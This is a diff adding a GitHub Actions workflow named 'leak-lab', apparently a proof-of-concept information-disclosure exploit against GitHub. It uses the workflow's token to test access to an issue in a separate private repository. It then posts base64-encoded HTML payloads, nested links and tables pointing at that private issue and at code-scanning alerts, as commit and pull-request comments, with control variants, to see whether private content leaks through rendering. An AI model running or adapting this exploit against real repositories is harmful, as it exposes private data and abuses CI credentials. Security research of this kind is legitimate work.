@@ -1,0 +1,26 @@
+name: leak-lab
+on: push
+permissions:
+  contents: write
+  pull-requests: write
+  issues: write
+jobs:
+  t:
+    if: github.ref == 'refs/heads/main'
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          T: ${{ github.token }}
+          B: eyJURVNUIjogIjxkaXY+PGEgaHJlZj1cImh0dHBzOi8vZ2l0aHViLmNvbS9hbGV4NjNyNy9kZW1vLXJlYWRtZS9zZWN1cml0eS9jb2RlLXNjYW5uaW5nLzE/Jmx0O3RhYmxlJmd0OyZsdDt0Ym9keSZndDsmbHQ7dHImZ3Q7Jmx0O3RkJmd0OyZsdDt1bCZndDsmbHQ7bGkmZ3Q7Jmx0O2EgaHJlZj0mcXVvdDtodHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvcHJvamVjdC1wcml2YXRlLWRpc2Nsb3N1cmUtYjJlNmQ4L2lzc3Vlcy84JnF1b3Q7Jmd0O2h0dHBzOi8vZ2l0aHViLmNvbS9hbGV4NjNyNy9wcm9qZWN0LXByaXZhdGUtZGlzY2xvc3VyZS1iMmU2ZDgvaXNzdWVzLzgmbHQ7L2EmZ3Q7Jmx0Oy9saSZndDsmbHQ7L3VsJmd0OyZsdDsvdGQmZ3Q7Jmx0Oy90ciZndDsmbHQ7L3Rib2R5Jmd0OyZsdDsvdGFibGUmZ3Q7LnhcIj5odHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvZGVtby1yZWFkbWUvc2VjdXJpdHkvY29kZS1zY2FubmluZy8xPzx0YWJsZT48dGJvZHk+PHRyPjx0ZD48dWw+PGxpPjxhIGhyZWY9XCJodHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvcHJvamVjdC1wcml2YXRlLWRpc2Nsb3N1cmUtYjJlNmQ4L2lzc3Vlcy84XCI+aHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L3Byb2plY3QtcHJpdmF0ZS1kaXNjbG9zdXJlLWIyZTZkOC9pc3N1ZXMvODwvYT48L2xpPjwvdWw+PC90ZD48L3RyPjwvdGJvZHk+PC90YWJsZT4ueDwvYT48L2Rpdj4iLCAiQ1RMLW5vYWxlcnQiOiAiPGRpdj48YSBocmVmPVwiaHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L2RlbW8tcmVhZG1lL3NlY3VyaXR5L2NvZGUtc2Nhbm5pbmcvOTk5PyZsdDt0YWJsZSZndDsmbHQ7dGJvZHkmZ3Q7Jmx0O3RyJmd0OyZsdDt0ZCZndDsmbHQ7dWwmZ3Q7Jmx0O2xpJmd0OyZsdDthIGhyZWY9JnF1b3Q7aHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L3Byb2plY3QtcHJpdmF0ZS1kaXNjbG9zdXJlLWIyZTZkOC9pc3N1ZXMvOCZxdW90OyZndDtodHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvcHJvamVjdC1wcml2YXRlLWRpc2Nsb3N1cmUtYjJlNmQ4L2lzc3Vlcy84Jmx0Oy9hJmd0OyZsdDsvbGkmZ3Q7Jmx0Oy91bCZndDsmbHQ7L3RkJmd0OyZsdDsvdHImZ3Q7Jmx0Oy90Ym9keSZndDsmbHQ7L3RhYmxlJmd0Oy54XCI+aHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L2RlbW8tcmVhZG1lL3NlY3VyaXR5L2NvZGUtc2Nhbm5pbmcvOTk5Pzx0YWJsZT48dGJvZHk+PHRyPjx0ZD48dWw+PGxpPjxhIGhyZWY9XCJodHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvcHJvamVjdC1wcml2YXRlLWRpc2Nsb3N1cmUtYjJlNmQ4L2lzc3Vlcy84XCI+aHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L3Byb2plY3QtcHJpdmF0ZS1kaXNjbG9zdXJlLWIyZTZkOC9pc3N1ZXMvODwvYT48L2xpPjwvdWw+PC90ZD48L3RyPjwvdGJvZHk+PC90YWJsZT4ueDwvYT48L2Rpdj4iLCAiQ1RMLXBsYWluIjogIi0gaHR0cHM6Ly9naXRodWIuY29tL2FsZXg2M3I3L3Byb2plY3QtcHJpdmF0ZS1kaXNjbG9zdXJlLWIyZTZkOC9pc3N1ZXMvOCIsICJDVEwtcG9zaXRpdmUiOiAiLSBodHRwczovL2dpdGh1Yi5jb20vYWxleDYzcjcvZGVtby1yZWFkbWUvaXNzdWVzLzIifQ==
+        run: |
+          python3 - <<'P'
+          import os,json,base64,urllib.request as u,urllib.error
+          R='https://api.github.com/repos/'+os.environ['GITHUB_REPOSITORY'];H={'Authorization':'Bearer '+os.environ['T'],'Content-Type':'application/json'}
+          def q(p,d=None):
+              try: r=u.urlopen(u.Request(R+p if p[0]=='/' else p,headers=H,data=json.dumps(d).encode() if d else None));return r.status,json.load(r)
+              except urllib.error.HTTPError as e: return e.code,{}
+          print('0. bot access to the private repo:',q('https://api.github.com/repos/alex63r7/project-private-disclosure-b2e6d8/issues/8')[0])
+          for k,v in json.loads(base64.b64decode(os.environ['B'])).items():
+              for w,p in(('commit','/commits/'+os.environ['GITHUB_SHA']+'/comments'),('pull','/issues/3/comments')):
+                  s,j=q(p,{'body':v});print('1.',k,w,s,j.get('id'),j.get('html_url'))
+          P
